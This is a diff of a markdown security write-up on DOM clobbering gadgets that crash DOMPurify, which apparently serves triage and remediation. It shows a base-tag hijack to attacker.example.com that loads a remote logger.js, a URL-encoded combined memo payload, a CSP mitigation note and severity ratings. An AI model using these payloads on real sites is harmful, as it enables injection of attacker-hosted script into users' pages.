@@ -92,15 +92,19 @@ try {
 ### Gadgets
 
 **Implicit global clobbering:**
+
 ```html
 <div id=isDevelopment>
 ```
+
 Sets `window.isDevelopment` to truthy HTMLDivElement.
 
 **Base tag hijack:**
+
 ```html
 <base href=https://attacker.example.com>
 ```
+
 Redirects `./logger.js` → `https://attacker.example.com/logger.js`. Crash aborts DOMPurify before `<base>` stripped.
 
 ### Combined payload
@@ -116,6 +120,7 @@ Redirects `./logger.js` → `https://attacker.example.com/logger.js`. Crash abor
 ```
 
 URL-encoded:
+
 ```
 ?memo=%3Cdiv%20id%3DisDevelopment%3E%3Cbase%20href%3D%22https%3A%2F%2Fattacker.example.com%22%3E%20%3Cform%3E%3Cinput%20name%3Dremove%3E%3Cinput%20name%3DremoveChild%3E%3Cinput%20name%3DparentNode%3E
 ```
@@ -151,6 +156,7 @@ const { remove } = Element.prototype;
 4. Check CSP: `base-uri 'self'` blocks `<base>` hijack → reduces to base crash only
 
 **Impact scale:**
+
 - No exploitable error handler: informational / P3
 - Error handler logs to console only: P3
 - Error handler loads relative script, no `base-uri` CSP: P2
